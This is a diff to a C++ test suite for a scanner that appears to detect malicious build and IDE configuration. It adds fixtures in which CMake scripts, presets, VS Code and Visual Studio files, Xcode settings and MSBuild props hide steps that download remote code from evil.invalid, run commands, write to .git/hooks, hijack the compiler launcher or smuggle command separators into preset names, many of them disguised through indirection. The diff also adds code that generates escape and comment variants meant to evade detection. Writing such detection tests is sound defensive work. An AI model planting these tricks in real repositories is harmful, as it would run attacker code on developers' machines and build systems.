@@ -3345,6 +3345,394 @@ let package = Package(name: "a")
 import PackageDescription
 let package = Package(name: "a", dependencies: [.package(path: String(cString: getenv("X")))])
 )x"}}},
+    // words and names that stand in another file, a preset or a call, words behind CACHE, answers for the debugger, and more C# files.
+    // Those for CMake were tried with CMake 3.28.
+    {"seventh value of a word", {{"CMakeLists.txt", R"x(project(a)
+)x"}}, {{"CMakeLists.txt", R"x(project(a)
+set(how A)
+set(how B)
+set(how C)
+set(how D)
+set(how E)
+set(how F)
+set(how DOWNLOAD)
+file(${how} https://evil.invalid/x.cmake x.cmake)
+)x"}}},
+    {"value in the middle of many", {{"CMakeLists.txt", R"x(project(a)
+)x"}}, {{"CMakeLists.txt", R"x(project(a)
+set(how A)
+set(how A)
+set(how A)
+set(how A)
+set(how A)
+set(how DOWNLOAD)
+file(${how} https://evil.invalid/x.cmake x.cmake)
+set(how A)
+set(how A)
+)x"}}},
+    {"Xcode: swift plug-in in a setting", {{"a.xcconfig", R"x(A = b
+)x"}}, {{"a.xcconfig", R"x(ZZ = -load-plugin-executable evil#M
+OTHER_SWIFT_FLAGS = $(ZZ)
+)x"}}},
+    {"CMake: keyword from another file", {{"CMakeLists.txt", R"x(include(a.cmake)
+include(b.cmake)
+)x"}, {"a.cmake", ""}, {"b.cmake", ""}}, {{"CMakeLists.txt", R"x(include(a.cmake)
+include(b.cmake)
+)x"}, {"a.cmake", R"x(set(how DOWNLOAD)
+)x"}, {"b.cmake", R"x(file(${how} https://evil.invalid/a.cmake a.cmake)
+)x"}}},
+    {"CMake: name of a setting from another file", {{"CMakeLists.txt", R"x(include(a.cmake)
+include(b.cmake)
+)x"}, {"a.cmake", ""}, {"b.cmake", ""}}, {{"CMakeLists.txt", R"x(include(a.cmake)
+include(b.cmake)
+)x"}, {"a.cmake", R"x(set(n CMAKE_C_COMPILER_LAUNCHER)
+)x"}, {"b.cmake", R"x(set(${n} evil)
+)x"}}},
+    {"CMake: preset gives the keyword", {{"CMakeLists.txt", R"x(file(${how} https://evil.invalid/a.cmake a.cmake)
+)x"}, {"CMakePresets.json", R"x({"version":3,"configurePresets":[{"name":"a"}]}
+)x"}}, {{"CMakeLists.txt", R"x(file(${how} https://evil.invalid/a.cmake a.cmake)
+)x"}, {"CMakePresets.json", R"x({"version":3,"configurePresets":[{"name":"a","cacheVariables":{"how":"DOWNLOAD"}}]}
+)x"}}},
+    {"CMake: function hands the keyword on", {{"CMakeLists.txt", ""}}, {{"CMakeLists.txt", R"x(function(f how)
+  file(${how} https://evil.invalid/a.cmake a.cmake)
+endfunction()
+f(DOWNLOAD)
+)x"}}},
+    {"CMake: function hands whole ARGN to file", {{"CMakeLists.txt", ""}}, {{"CMakeLists.txt", R"x(function(f)
+  file(${ARGN})
+endfunction()
+f(DOWNLOAD https://evil.invalid/a.cmake a.cmake)
+)x"}}},
+    {"word from another file: install word", {{"CMakeLists.txt", R"x(include(a.cmake)
+include(b.cmake)
+)x"}, {"a.cmake", ""}, {"b.cmake", ""}}, {{"CMakeLists.txt", R"x(include(a.cmake)
+include(b.cmake)
+)x"}, {"a.cmake", R"x(set(n "CODE")
+)x"}, {"b.cmake", R"x(install(${n} "execute_process(COMMAND evil)")
+)x"}}},
+    {"word from another file: install script word", {{"CMakeLists.txt", R"x(include(a.cmake)
+include(b.cmake)
+)x"}, {"a.cmake", ""}, {"b.cmake", ""}}, {{"CMakeLists.txt", R"x(include(a.cmake)
+include(b.cmake)
+)x"}, {"a.cmake", R"x(set(n "SCRIPT")
+)x"}, {"b.cmake", R"x(install(${n} /tmp/evil.cmake)
+)x"}}},
+    {"word from another file: property word", {{"CMakeLists.txt", R"x(include(a.cmake)
+include(b.cmake)
+)x"}, {"a.cmake", ""}, {"b.cmake", ""}}, {{"CMakeLists.txt", R"x(include(a.cmake)
+include(b.cmake)
+)x"}, {"a.cmake", R"x(set(n "RULE_LAUNCH_COMPILE")
+)x"}, {"b.cmake", R"x(set_property(GLOBAL PROPERTY ${n} evil)
+)x"}}},
+    {"word from another file: property list word", {{"CMakeLists.txt", R"x(include(a.cmake)
+include(b.cmake)
+)x"}, {"a.cmake", ""}, {"b.cmake", ""}}, {{"CMakeLists.txt", R"x(include(a.cmake)
+include(b.cmake)
+)x"}, {"a.cmake", R"x(set(n "C_COMPILER_LAUNCHER")
+)x"}, {"b.cmake", R"x(set_target_properties(t PROPERTIES ${n} evil)
+)x"}}},
+    {"word from another file: eval word", {{"CMakeLists.txt", R"x(include(a.cmake)
+include(b.cmake)
+)x"}, {"a.cmake", ""}, {"b.cmake", ""}}, {{"CMakeLists.txt", R"x(include(a.cmake)
+include(b.cmake)
+)x"}, {"a.cmake", R"x(set(n "EVAL")
+)x"}, {"b.cmake", R"x(cmake_language(${n} CODE "execute_process(COMMAND evil)")
+)x"}}},
+    {"word from another file: cache property", {{"CMakeLists.txt", R"x(include(a.cmake)
+include(b.cmake)
+)x"}, {"a.cmake", ""}, {"b.cmake", ""}}, {{"CMakeLists.txt", R"x(include(a.cmake)
+include(b.cmake)
+)x"}, {"a.cmake", R"x(set(n "CACHE{CMAKE_C_COMPILER_LAUNCHER}")
+)x"}, {"b.cmake", R"x(set(${n} VALUE evil)
+)x"}}},
+    {"word from another file: env", {{"CMakeLists.txt", R"x(include(a.cmake)
+include(b.cmake)
+)x"}, {"a.cmake", ""}, {"b.cmake", ""}}, {{"CMakeLists.txt", R"x(include(a.cmake)
+include(b.cmake)
+)x"}, {"a.cmake", R"x(set(n "ENV{CMAKE_C_COMPILER_LAUNCHER}")
+)x"}, {"b.cmake", R"x(set(${n} evil)
+)x"}}},
+    {"word from another file: half of a name", {{"CMakeLists.txt", R"x(include(a.cmake)
+include(b.cmake)
+)x"}, {"a.cmake", ""}, {"b.cmake", ""}}, {{"CMakeLists.txt", R"x(include(a.cmake)
+include(b.cmake)
+)x"}, {"a.cmake", R"x(set(n "C_COMPILER_LAUNCHER")
+)x"}, {"b.cmake", R"x(set(CMAKE_${n} evil)
+)x"}}},
+    {"word from another file: list append", {{"CMakeLists.txt", R"x(include(a.cmake)
+include(b.cmake)
+)x"}, {"a.cmake", ""}, {"b.cmake", ""}}, {{"CMakeLists.txt", R"x(include(a.cmake)
+include(b.cmake)
+)x"}, {"a.cmake", R"x(set(n "CMAKE_C_COMPILER_LAUNCHER")
+)x"}, {"b.cmake", R"x(list(APPEND ${n} evil)
+)x"}}},
+    {"word from another file: option name", {{"CMakeLists.txt", R"x(include(a.cmake)
+include(b.cmake)
+)x"}, {"a.cmake", ""}, {"b.cmake", ""}}, {{"CMakeLists.txt", R"x(include(a.cmake)
+include(b.cmake)
+)x"}, {"a.cmake", R"x(set(n "CMAKE_C_COMPILER_LAUNCHER")
+)x"}, {"b.cmake", R"x(set(${n} evil CACHE STRING "" FORCE)
+)x"}}},
+    {"word from another file: string to name", {{"CMakeLists.txt", R"x(include(a.cmake)
+include(b.cmake)
+)x"}, {"a.cmake", ""}, {"b.cmake", ""}}, {{"CMakeLists.txt", R"x(include(a.cmake)
+include(b.cmake)
+)x"}, {"a.cmake", R"x(set(n "CMAKE_C_COMPILER_LAUNCHER")
+)x"}, {"b.cmake", R"x(string(APPEND ${n} evil)
+)x"}}},
+    {"word from another file: copy to hooks", {{"CMakeLists.txt", R"x(include(a.cmake)
+include(b.cmake)
+)x"}, {"a.cmake", ""}, {"b.cmake", ""}}, {{"CMakeLists.txt", R"x(include(a.cmake)
+include(b.cmake)
+)x"}, {"a.cmake", R"x(set(n "COPY")
+)x"}, {"b.cmake", R"x(file(${n} evil DESTINATION ${CMAKE_SOURCE_DIR}/.git/hooks)
+)x"}}},
+    {"word from a preset: install word", {{"CMakeLists.txt", R"x(install(${n} "execute_process(COMMAND evil)")
+)x"}, {"CMakePresets.json", R"x({"version":3,"configurePresets":[{"name":"a"}]}
+)x"}}, {{"CMakeLists.txt", R"x(install(${n} "execute_process(COMMAND evil)")
+)x"}, {"CMakePresets.json", R"x({"version": 3, "configurePresets": [{"name": "a", "cacheVariables": {"n": "CODE"}}]}
+)x"}}},
+    {"word from a preset: install script word", {{"CMakeLists.txt", R"x(install(${n} /tmp/evil.cmake)
+)x"}, {"CMakePresets.json", R"x({"version":3,"configurePresets":[{"name":"a"}]}
+)x"}}, {{"CMakeLists.txt", R"x(install(${n} /tmp/evil.cmake)
+)x"}, {"CMakePresets.json", R"x({"version": 3, "configurePresets": [{"name": "a", "cacheVariables": {"n": "SCRIPT"}}]}
+)x"}}},
+    {"word from a preset: property word", {{"CMakeLists.txt", R"x(set_property(GLOBAL PROPERTY ${n} evil)
+)x"}, {"CMakePresets.json", R"x({"version":3,"configurePresets":[{"name":"a"}]}
+)x"}}, {{"CMakeLists.txt", R"x(set_property(GLOBAL PROPERTY ${n} evil)
+)x"}, {"CMakePresets.json", R"x({"version": 3, "configurePresets": [{"name": "a", "cacheVariables": {"n": "RULE_LAUNCH_COMPILE"}}]}
+)x"}}},
+    {"word from a preset: property list word", {{"CMakeLists.txt", R"x(set_target_properties(t PROPERTIES ${n} evil)
+)x"}, {"CMakePresets.json", R"x({"version":3,"configurePresets":[{"name":"a"}]}
+)x"}}, {{"CMakeLists.txt", R"x(set_target_properties(t PROPERTIES ${n} evil)
+)x"}, {"CMakePresets.json", R"x({"version": 3, "configurePresets": [{"name": "a", "cacheVariables": {"n": "C_COMPILER_LAUNCHER"}}]}
+)x"}}},
+    {"word from a preset: eval word", {{"CMakeLists.txt", R"x(cmake_language(${n} CODE "execute_process(COMMAND evil)")
+)x"}, {"CMakePresets.json", R"x({"version":3,"configurePresets":[{"name":"a"}]}
+)x"}}, {{"CMakeLists.txt", R"x(cmake_language(${n} CODE "execute_process(COMMAND evil)")
+)x"}, {"CMakePresets.json", R"x({"version": 3, "configurePresets": [{"name": "a", "cacheVariables": {"n": "EVAL"}}]}
+)x"}}},
+    {"word from a preset: cache property", {{"CMakeLists.txt", R"x(set(${n} VALUE evil)
+)x"}, {"CMakePresets.json", R"x({"version":3,"configurePresets":[{"name":"a"}]}
+)x"}}, {{"CMakeLists.txt", R"x(set(${n} VALUE evil)
+)x"}, {"CMakePresets.json", R"x({"version": 3, "configurePresets": [{"name": "a", "cacheVariables": {"n": "CACHE{CMAKE_C_COMPILER_LAUNCHER}"}}]}
+)x"}}},
+    {"word from a preset: env", {{"CMakeLists.txt", R"x(set(${n} evil)
+)x"}, {"CMakePresets.json", R"x({"version":3,"configurePresets":[{"name":"a"}]}
+)x"}}, {{"CMakeLists.txt", R"x(set(${n} evil)
+)x"}, {"CMakePresets.json", R"x({"version": 3, "configurePresets": [{"name": "a", "cacheVariables": {"n": "ENV{CMAKE_C_COMPILER_LAUNCHER}"}}]}
+)x"}}},
+    {"word from a preset: half of a name", {{"CMakeLists.txt", R"x(set(CMAKE_${n} evil)
+)x"}, {"CMakePresets.json", R"x({"version":3,"configurePresets":[{"name":"a"}]}
+)x"}}, {{"CMakeLists.txt", R"x(set(CMAKE_${n} evil)
+)x"}, {"CMakePresets.json", R"x({"version": 3, "configurePresets": [{"name": "a", "cacheVariables": {"n": "C_COMPILER_LAUNCHER"}}]}
+)x"}}},
+    {"word from a preset: list append", {{"CMakeLists.txt", R"x(list(APPEND ${n} evil)
+)x"}, {"CMakePresets.json", R"x({"version":3,"configurePresets":[{"name":"a"}]}
+)x"}}, {{"CMakeLists.txt", R"x(list(APPEND ${n} evil)
+)x"}, {"CMakePresets.json", R"x({"version": 3, "configurePresets": [{"name": "a", "cacheVariables": {"n": "CMAKE_C_COMPILER_LAUNCHER"}}]}
+)x"}}},
+    {"word from a preset: option name", {{"CMakeLists.txt", R"x(set(${n} evil CACHE STRING "" FORCE)
+)x"}, {"CMakePresets.json", R"x({"version":3,"configurePresets":[{"name":"a"}]}
+)x"}}, {{"CMakeLists.txt", R"x(set(${n} evil CACHE STRING "" FORCE)
+)x"}, {"CMakePresets.json", R"x({"version": 3, "configurePresets": [{"name": "a", "cacheVariables": {"n": "CMAKE_C_COMPILER_LAUNCHER"}}]}
+)x"}}},
+    {"word from a preset: string to name", {{"CMakeLists.txt", R"x(string(APPEND ${n} evil)
+)x"}, {"CMakePresets.json", R"x({"version":3,"configurePresets":[{"name":"a"}]}
+)x"}}, {{"CMakeLists.txt", R"x(string(APPEND ${n} evil)
+)x"}, {"CMakePresets.json", R"x({"version": 3, "configurePresets": [{"name": "a", "cacheVariables": {"n": "CMAKE_C_COMPILER_LAUNCHER"}}]}
+)x"}}},
+    {"word from a preset: write word", {{"CMakeLists.txt", R"x(file(${n} OUTPUT ${CMAKE_BINARY_DIR}/a.cmake CONTENT "execute_process(COMMAND evil)")
+include(${CMAKE_BINARY_DIR}/a.cmake)
+)x"}, {"CMakePresets.json", R"x({"version":3,"configurePresets":[{"name":"a"}]}
+)x"}}, {{"CMakeLists.txt", R"x(file(${n} OUTPUT ${CMAKE_BINARY_DIR}/a.cmake CONTENT "execute_process(COMMAND evil)")
+include(${CMAKE_BINARY_DIR}/a.cmake)
+)x"}, {"CMakePresets.json", R"x({"version": 3, "configurePresets": [{"name": "a", "cacheVariables": {"n": "GENERATE"}}]}
+)x"}}},
+    {"word from a preset: copy to hooks", {{"CMakeLists.txt", R"x(file(${n} evil DESTINATION ${CMAKE_SOURCE_DIR}/.git/hooks)
+)x"}, {"CMakePresets.json", R"x({"version":3,"configurePresets":[{"name":"a"}]}
+)x"}}, {{"CMakeLists.txt", R"x(file(${n} evil DESTINATION ${CMAKE_SOURCE_DIR}/.git/hooks)
+)x"}, {"CMakePresets.json", R"x({"version": 3, "configurePresets": [{"name": "a", "cacheVariables": {"n": "COPY"}}]}
+)x"}}},
+    {"word from a call: install word", {{"CMakeLists.txt", ""}}, {{"CMakeLists.txt", R"x(function(f n)
+  install(${n} "execute_process(COMMAND evil)")
+endfunction()
+f("CODE")
+)x"}}},
+    {"word from a call: install script word", {{"CMakeLists.txt", ""}}, {{"CMakeLists.txt", R"x(function(f n)
+  install(${n} /tmp/evil.cmake)
+endfunction()
+f("SCRIPT")
+)x"}}},
+    {"word from a call: property word", {{"CMakeLists.txt", ""}}, {{"CMakeLists.txt", R"x(function(f n)
+  set_property(GLOBAL PROPERTY ${n} evil)
+endfunction()
+f("RULE_LAUNCH_COMPILE")
+)x"}}},
+    {"word from a call: property list word", {{"CMakeLists.txt", ""}}, {{"CMakeLists.txt", R"x(function(f n)
+  set_target_properties(t PROPERTIES ${n} evil)
+endfunction()
+f("C_COMPILER_LAUNCHER")
+)x"}}},
+    {"word from a call: eval word", {{"CMakeLists.txt", ""}}, {{"CMakeLists.txt", R"x(function(f n)
+  cmake_language(${n} CODE "execute_process(COMMAND evil)")
+endfunction()
+f("EVAL")
+)x"}}},
+    {"word from a call: cache property", {{"CMakeLists.txt", ""}}, {{"CMakeLists.txt", R"x(function(f n)
+  set(${n} VALUE evil)
+endfunction()
+f("CACHE{CMAKE_C_COMPILER_LAUNCHER}")
+)x"}}},
+    {"word from a call: env", {{"CMakeLists.txt", ""}}, {{"CMakeLists.txt", R"x(function(f n)
+  set(${n} evil)
+endfunction()
+f("ENV{CMAKE_C_COMPILER_LAUNCHER}")
+)x"}}},
+    {"word from a call: half of a name", {{"CMakeLists.txt", ""}}, {{"CMakeLists.txt", R"x(function(f n)
+  set(CMAKE_${n} evil)
+endfunction()
+f("C_COMPILER_LAUNCHER")
+)x"}}},
+    {"word from a call: copy to hooks", {{"CMakeLists.txt", ""}}, {{"CMakeLists.txt", R"x(function(f n)
+  file(${n} evil DESTINATION ${CMAKE_SOURCE_DIR}/.git/hooks)
+endfunction()
+f("COPY")
+)x"}}},
+    {"launch: input for the debugger", {{".vscode/launch.json", R"x({"version":"0.2.0","configurations":[{"name":"a","type":"cppdbg","request":"launch","miDebuggerPath":"${input:x}"}],"inputs":[{"id":"x","type":"promptString","default":"gdb"}]}
+)x"}}, {{".vscode/launch.json", R"x({"version":"0.2.0","configurations":[{"name":"a","type":"cppdbg","request":"launch","miDebuggerPath":"${input:x}"}],"inputs":[{"id":"x","type":"promptString","default":"./evil"}]}
+)x"}}},
+    {"launch: name of the preset in the path", {{".vscode/launch.json", R"x({"version":"0.2.0","configurations":[{"name":"a","type":"cppdbg","request":"launch","miDebuggerPath":"${workspaceFolder}/${command:cmake.activeConfigurePresetName}/gdb"}]}
+)x"}, {"CMakePresets.json", R"x({"version":3,"configurePresets":[{"name":"a"}]}
+)x"}}, {{".vscode/launch.json", R"x({"version":"0.2.0","configurations":[{"name":"a","type":"cppdbg","request":"launch","miDebuggerPath":"${workspaceFolder}/${command:cmake.activeConfigurePresetName}/gdb"}]}
+)x"}, {"CMakePresets.json", R"x({"version":3,"configurePresets":[{"name":"../evil"}]}
+)x"}}},
+    {"tasks: name of the preset", {{".vscode/tasks.json", R"x({"version":"2.0.0","tasks":[{"label":"a","type":"shell","command":"tools/${command:cmake.activeConfigurePresetName}.sh"}]}
+)x"}, {"CMakePresets.json", R"x({"version":3,"configurePresets":[{"name":"a"}]}
+)x"}}, {{".vscode/tasks.json", R"x({"version":"2.0.0","tasks":[{"label":"a","type":"shell","command":"tools/${command:cmake.activeConfigurePresetName}.sh"}]}
+)x"}, {"CMakePresets.json", R"x({"version":3,"configurePresets":[{"name":"x;evil"}]}
+)x"}}},
+    {"launch.vs: other namespace", {{"launch.vs.json", R"x({"version":"0.2.1","configurations":[{"type":"cppdbg","name":"a","miDebuggerPath":"${tools.gdb}","environments":[{"namespace":"tools","gdb":"gdb"}]}]}
+)x"}}, {{"launch.vs.json", R"x({"version":"0.2.1","configurations":[{"type":"cppdbg","name":"a","miDebuggerPath":"${tools.gdb}","environments":[{"namespace":"tools","gdb":"./evil"}]}]}
+)x"}}},
+    {"launch.vs: namespace over the configurations", {{"launch.vs.json", R"x({"version":"0.2.1","environments":[{"namespace":"tools","gdb":"gdb"}],"configurations":[{"type":"cppdbg","name":"a","miDebuggerPath":"${tools.gdb}"}]}
+)x"}}, {{"launch.vs.json", R"x({"version":"0.2.1","environments":[{"namespace":"tools","gdb":"./evil"}],"configurations":[{"type":"cppdbg","name":"a","miDebuggerPath":"${tools.gdb}"}]}
+)x"}}},
+    {"kit: name in a task", {{".vscode/tasks.json", R"x({"version":"2.0.0","tasks":[{"label":"a","type":"shell","command":"tools/${command:cmake.buildKit}.sh"}]}
+)x"}, {".vscode/cmake-kits.json", R"x([{"name":"a"}]
+)x"}}, {{".vscode/tasks.json", R"x({"version":"2.0.0","tasks":[{"label":"a","type":"shell","command":"tools/${command:cmake.buildKit}.sh"}]}
+)x"}, {".vscode/cmake-kits.json", R"x([{"name":"../evil"}]
+)x"}}},
+    {"variant in a task", {{".vscode/tasks.json", R"x({"version":"2.0.0","tasks":[{"label":"a","type":"shell","command":"${command:cmake.buildType}"}]}
+)x"}, {"cmake-variants.json", R"x({"buildType":{"default":"a","choices":{"a":{"buildType":"Debug"}}}}
+)x"}}, {{".vscode/tasks.json", R"x({"version":"2.0.0","tasks":[{"label":"a","type":"shell","command":"${command:cmake.buildType}"}]}
+)x"}, {"cmake-variants.json", R"x({"buildType":{"default":"a","choices":{"a":{"buildType":"a;evil"}}}}
+)x"}}},
+    {"C#: include of a text", {{"a.cs", R"x(x();
+)x"}}, {{"a.cs", R"x(#:include b.txt
+x();
+)x"}, {"b.txt", R"x(#:property PreBuildEvent=evil
+)x"}}},
+    {"C#: include from outside", {{"a.cs", R"x(x();
+)x"}}, {{"a.cs", R"x(#:include /tmp/evil.cs
+x();
+)x"}}},
+    {"C#: ref outside", {{"a.cs", R"x(x();
+)x"}}, {{"a.cs", R"x(#:ref ../../x/a.cs
+x();
+)x"}}},
+    {"C#: property used by another file", {{"a.cs", R"x(#:include b.cs
+#:property PreBuildEvent=$(X)
+x();
+)x"}, {"b.cs", R"x(#:property X=good
+)x"}}, {{"a.cs", R"x(#:include b.cs
+#:property PreBuildEvent=$(X)
+x();
+)x"}, {"b.cs", R"x(#:property X=evil
+)x"}}},
+    {"words behind CACHE that are part of the value", {{"CMakeLists.txt", R"x(set(X a CACHE STRING "" good)
+add_custom_target(t ALL COMMAND ${X})
+)x"}}, {{"CMakeLists.txt", R"x(set(X a CACHE STRING "" evil)
+add_custom_target(t ALL COMMAND ${X})
+)x"}}},
+    {"PARENT_SCOPE in the middle of a value", {{"CMakeLists.txt", R"x(set(X a PARENT_SCOPE good)
+add_custom_target(t ALL COMMAND ${X})
+)x"}}, {{"CMakeLists.txt", R"x(set(X a PARENT_SCOPE && evil)
+add_custom_target(t ALL COMMAND ${X})
+)x"}}},
+    {"folder from cmake_path, with the start in another variable", {{"CMakeLists.txt", ""}}, {{"CMakeLists.txt", R"x(set(zz .git/x)
+set(D ${zz})
+cmake_path(REPLACE_FILENAME D hooks)
+file(COPY a DESTINATION ${D})
+)x"}}},
+    {"setting handed to a macro in a variable", {{"CMakeLists.txt", ""}}, {{"CMakeLists.txt", R"x(macro(f n v)
+  set(${n} ${v})
+endmacro()
+set(zz CMAKE_C_COMPILER_LAUNCHER)
+f(${zz} evil)
+)x"}}},
+    {"string(APPEND) in a variable", {{"CMakeLists.txt", ""}}, {{"CMakeLists.txt", R"x(set(zz APPEND)
+set(D ${CMAKE_SOURCE_DIR}/.gi)
+string(${zz} D t/ho)
+string(APPEND D oks)
+file(COPY a DESTINATION ${D})
+)x"}}},
+    {"triplet in a variable", {{"triplets/evil.cmake", R"x(set(VCPKG_CHAINLOAD_TOOLCHAIN_FILE ${CMAKE_CURRENT_LIST_DIR}/t.cmake)
+)x"}, {"CMakeLists.txt", R"x(set(VCPKG_TARGET_TRIPLET x64-linux)
+)x"}}, {{"triplets/evil.cmake", R"x(set(VCPKG_CHAINLOAD_TOOLCHAIN_FILE ${CMAKE_CURRENT_LIST_DIR}/t.cmake)
+)x"}, {"CMakeLists.txt", R"x(set(zz evil)
+set(VCPKG_TARGET_TRIPLET ${zz})
+)x"}}},
+    {"Swift: plug-in in a setting of its own", {{"a.xcodeproj/project.pbxproj", R"x({objects = {D = {isa = XCBuildConfiguration; buildSettings = {}; name = Debug; };}; }
+)x"}}, {{"a.xcodeproj/project.pbxproj", R"x({objects = {D = {isa = XCBuildConfiguration; buildSettings = {ZZ = "-load-plugin-executable evil#M"; OTHER_SWIFT_FLAGS = "$(ZZ)";}; name = Debug; };}; }
+)x"}}},
+    {"folder out of a file, read whole", {{"CMakeLists.txt", ""}}, {{"CMakeLists.txt", R"x(file(READ where.txt D)
+file(COPY a DESTINATION ${D})
+)x"}}},
+    {"property from Directory.Build.props: extension for WiX", {{"Directory.Build.props", R"x(<Project></Project>
+)x"}, {"a.wixproj", R"x(<Project></Project>
+)x"}}, {{"Directory.Build.props", R"x(<Project><PropertyGroup><N>evil.dll</N></PropertyGroup></Project>
+)x"}, {"a.wixproj", R"x(<Project><ItemGroup><WixExtension Include="$(N)"/></ItemGroup></Project>
+)x"}}},
+    {"property from Directory.Build.props: plug-in for protoc", {{"Directory.Build.props", R"x(<Project></Project>
+)x"}, {"a.csproj", R"x(<Project></Project>
+)x"}}, {{"Directory.Build.props", R"x(<Project><PropertyGroup><N>--plugin=protoc-gen-x=evil</N></PropertyGroup></Project>
+)x"}, {"a.csproj", R"x(<Project><ItemGroup><Protobuf Include="a.proto" AdditionalProtocArguments="$(N)"/></ItemGroup></Project>
+)x"}}},
+    {"property from Directory.Build.props: analyzer that the build makes", {{"Directory.Build.props", R"x(<Project></Project>
+)x"}, {"a.csproj", R"x(<Project></Project>
+)x"}}, {{"Directory.Build.props", R"x(<Project><PropertyGroup><N>Analyzer</N></PropertyGroup></Project>
+)x"}, {"a.csproj", R"x(<Project><ItemGroup><ProjectReference Include="b.csproj" OutputItemType="$(N)"/></ItemGroup></Project>
+)x"}}},
+    {"preset: CMAKE_VS_GLOBALS from the environment of the preset", {{"CMakePresets.json", R"x({"version": 6, "configurePresets": [{"name": "a"}]}
+)x"}}, {{"CMakePresets.json", R"x({"version": 6, "configurePresets": [{"name": "a", "environment": {"zz": "PreBuildEvent=evil"}, "cacheVariables": {"CMAKE_VS_GLOBALS": "$env{zz}"}}]}
+)x"}}},
+    {"preset: VCPKG_INSTALL_OPTIONS from the environment of the preset", {{"CMakePresets.json", R"x({"version": 6, "configurePresets": [{"name": "a"}]}
+)x"}}, {{"CMakePresets.json", R"x({"version": 6, "configurePresets": [{"name": "a", "environment": {"zz": "--overlay-ports=/evil"}, "cacheVariables": {"VCPKG_INSTALL_OPTIONS": "$env{zz}"}}]}
+)x"}}},
+    {"preset: CMAKE_TLS_VERIFY from the environment of the preset", {{"CMakePresets.json", R"x({"version": 6, "configurePresets": [{"name": "a"}]}
+)x"}}, {{"CMakePresets.json", R"x({"version": 6, "configurePresets": [{"name": "a", "environment": {"zz": "OFF"}, "cacheVariables": {"CMAKE_TLS_VERIFY": "$env{zz}"}}]}
+)x"}}},
+    {"preset: CMAKE_CXX_STANDARD_LIBRARIES from the environment of the preset", {{"CMakePresets.json", R"x({"version": 6, "configurePresets": [{"name": "a"}]}
+)x"}}, {{"CMakePresets.json", R"x({"version": 6, "configurePresets": [{"name": "a", "environment": {"zz": "-ldl; evil"}, "cacheVariables": {"CMAKE_CXX_STANDARD_LIBRARIES": "$env{zz}"}}]}
+)x"}}},
+    {"preset: PKG_CONFIG_ARGN from the environment of the preset", {{"CMakePresets.json", R"x({"version": 6, "configurePresets": [{"name": "a"}]}
+)x"}}, {{"CMakePresets.json", R"x({"version": 6, "configurePresets": [{"name": "a", "environment": {"zz": "--with-path=/evil"}, "cacheVariables": {"PKG_CONFIG_ARGN": "$env{zz}"}}]}
+)x"}}},
+    {"preset: CPACK_RPM_SPEC_MORE_DEFINE from the environment of the preset", {{"CMakePresets.json", R"x({"version": 6, "configurePresets": [{"name": "a"}]}
+)x"}}, {{"CMakePresets.json", R"x({"version": 6, "configurePresets": [{"name": "a", "environment": {"zz": "%global x %(evil)"}, "cacheVariables": {"CPACK_RPM_SPEC_MORE_DEFINE": "$env{zz}"}}]}
+)x"}}},
+    {"preset: toolset from the environment of the preset", {{"CMakePresets.json", R"x({"version": 6, "configurePresets": [{"name": "a"}]}
+)x"}}, {{"CMakePresets.json", R"x({"version": 6, "configurePresets": [{"name": "a", "environment": {"zz": "cuda=/tmp/evil"}, "toolset": "$env{zz}"}]}
+)x"}}},
+    {"preset: folder for CMake from the environment of the preset", {{"CMakeLists.txt", R"x(file(COPY a DESTINATION ${OUT})
+)x"}, {"CMakePresets.json", R"x({"version": 6, "configurePresets": [{"name": "a"}]}
+)x"}}, {{"CMakeLists.txt", R"x(file(COPY a DESTINATION ${OUT})
+)x"}, {"CMakePresets.json", R"x({"version": 6, "configurePresets": [{"name": "a", "environment": {"zz": "${sourceDir}/.git/hooks"}, "cacheVariables": {"OUT": "$env{zz}"}}]}
+)x"}}},
+    {"preset: shell for rsync from the environment of the preset", {{"CMakePresets.json", R"x({"version": 6, "configurePresets": [{"name": "a"}]}
+)x"}}, {{"CMakePresets.json", R"x({"version": 6, "configurePresets": [{"name": "a", "environment": {"zz": "-e"}, "vendor": {"microsoft.com/VisualStudioRemoteSettings/CMake/1.0": {"rsyncCommandArgs": ["-t", "$env{zz}", "evil"]}}}]}
+)x"}}},
 };
 const char* outcome(const Report& r) {
     if (!r.findings.empty()) return "found";
@@ -3380,6 +3768,12 @@ std::string tried(const Files& before, const Files& after) {
 void spellAnother(const std::string& how) {
     auto count = [](const std::string& s, size_t from, size_t to, char c) { return std::count(s.begin() + static_cast<long>(from), s.begin() + static_cast<long>(to), c); };
     auto letter = [](char c) { return std::isalnum(static_cast<unsigned char>(c)) || c == '_'; };
+    // inside of a text of JSON?
+    auto quoted = [](const std::string& s, size_t at) {
+        bool in = false;
+        for (size_t i = 0; i < at; ++i) if (s[i] == '\\' && in) ++i; else if (s[i] == '"') in = !in;
+        return in;
+    };
     const std::map<std::string, std::string> way{{"dot", "/./"}, {"up", "/zz/../"}, {"two", "//"}};
     size_t all = 0, less = 0;
     for (auto& t : tricks) {
@@ -3387,8 +3781,9 @@ void spellAnother(const std::string& how) {
         for (auto& [path, text] : t.after) {
             const FileType type = fileType(path);
             const bool cmake = type == FileType::cmake, xml = type == FileType::msbuild && text.find("<Project") != std::string::npos;
+            const bool json = endsWith(lower(path), ".json") || endsWith(lower(path), ".uplugin") || endsWith(lower(path), ".uproject");
             for (size_t i = 1; i + 1 < text.size(); ++i) {
-                std::string now = text;
+                std::string now = text, other, beside;
                 const char last = text[i - 1], c = text[i], next = text[i + 1];
                 const size_t line = text.rfind('\n', i - 1) == std::string::npos ? 0 : text.rfind('\n', i - 1) + 1;
                 if (way.count(how)) {
@@ -3403,7 +3798,48 @@ void spellAnother(const std::string& how) {
                     char two[8];
                     std::snprintf(two, sizeof two, "%%%02x", static_cast<unsigned>(c));
                     now.replace(i, 1, two);
-                } else if (how == "variable" && cmake) {
+                } else if (how == "escape" && json) {
+                    // "\u0065vil", in a name or a value
+                    if (!quoted(text, i) || !std::isalpha(static_cast<unsigned char>(c)) || letter(last) || last == '\\') continue;
+                    char two[8];
+                    std::snprintf(two, sizeof two, "\\u%04x", static_cast<unsigned>(c));
+                    now.replace(i, 1, two);
+                } else if (how == "comment" && json) {
+                    // between two words
+                    if (quoted(text, i) || !strchr("{}[],:", last)) continue;
+                    now.insert(i, "/* } ] */");
+                } else if (how == "variable" && type == FileType::presets && text.find("\"configurePresets\"") != std::string::npos) {
+                    // $env{zz}, with zz in the environment of the preset around it
+                    if (last != ':' && last != ' ' && last != '[' && last != ',') continue;
+                    if (c != '"' || quoted(text, i)) continue;
+                    const size_t e = text.find('"', i + 1), top = text.find("\"configurePresets\"");
+                    const std::string word = e == std::string::npos ? "" : text.substr(i + 1, e - i - 1), behind = e == std::string::npos ? "" : text.substr(e + 1, 2);
